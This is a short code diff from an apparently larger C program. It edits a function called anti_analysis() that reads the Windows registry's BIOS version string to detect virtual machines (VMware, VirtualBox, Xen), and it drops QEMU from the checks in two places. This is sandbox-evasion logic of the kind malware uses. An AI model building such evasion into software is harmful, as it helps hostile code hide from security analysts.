@@ -1485,7 +1485,7 @@ BOOL anti_analysis() {
         char buffer[256];
         DWORD size = sizeof(buffer);
         if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "QEMU") || strstr(buffer, "XEN")) {
+            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "XEN")) {
                 printf("[-] Entorno virtualizado detectado.\n");
                 fflush(stdout);
                 RegCloseKey(hKey);
@@ -6172,7 +6172,7 @@ BOOL anti_analysis() {
         char buffer[256];
         DWORD size = sizeof(buffer);
         if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "QEMU") || strstr(buffer, "XEN")) {
+            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "XEN")) {
                 RegCloseKey(hKey);
                 return TRUE;
             }
